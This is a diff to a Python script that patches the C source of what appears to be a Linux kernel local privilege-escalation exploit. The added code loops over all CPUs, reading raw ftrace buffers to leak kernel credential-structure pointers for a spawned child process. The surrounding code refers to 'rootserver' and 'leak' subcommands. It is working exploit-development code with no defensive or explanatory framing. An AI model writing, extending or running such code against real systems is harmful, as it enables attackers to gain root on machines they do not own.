@@ -1144,6 +1144,49 @@ def main():
         die("spawn_wait_child block not found")
     text = text.replace(_spawn_old, _spawn_new)
 
+    # Read trace_cred_ptr from all CPUs (--cpu 0-7)
+    _tc_old = (
+        "        trace_wr(TR_PATH \"/tracing_on\", \"0\");\n"
+        "        long n = trace_read_cpu(cpu, raw, TRACE_BUF_BYTES);\n"
+        "\n"
+        "        if (n > 0) {\n"
+        "            (void)trace_cred_ptr(raw, n, (int)c);\n"
+        "            printf(\"[*] trace pairs=%d\\n\", g_npairs);\n"
+        "            if (hello_ok && g_npairs >= 2) {\n"
+        "                R = g_pair_cred[0];\n"
+        "                child = c;\n"
+        "                go = g;\n"
+        "                st = s;\n"
+        "            }\n"
+        "        }\n"
+        "    }\n"
+        "    free(raw);"
+    )
+
+    _tc_new = (
+        "        trace_wr(TR_PATH \"/tracing_on\", \"0\");\n"
+        "        /* Read trace from all CPUs (--cpu 0-7): trace_pipe_raw is per-CPU. */\n"
+        "        for (int _rc = 0; _rc < 8; _rc++) {\n"
+        "            long n = trace_read_cpu(_rc, raw, TRACE_BUF_BYTES);\n"
+        "            if (n <= 0) continue;\n"
+        "            (void)trace_cred_ptr(raw, n, (int)c);\n"
+        "            printf(\"[*] trace cpu=%d pairs=%d\\n\", _rc, g_npairs);\n"
+        "            if (hello_ok && g_npairs >= 2) {\n"
+        "                R = g_pair_cred[0];\n"
+        "                child = c;\n"
+        "                go = g;\n"
+        "                st = s;\n"
+        "                break;\n"
+        "            }\n"
+        "        }\n"
+        "    }\n"
+        "    free(raw);"
+    )
+
+    if text.count(_tc_old) != 1:
+        die("trace_read_cpu block not found")
+    text = text.replace(_tc_old, _tc_new)
+
     # Main dispatch: rootserver + leak + trace subcommands.
     anchor = "    if (argc > 1 && !strcmp(argv[1], \"wait\"))\n        return wait_child_main();\n"
     if text.count(anchor) != 1:
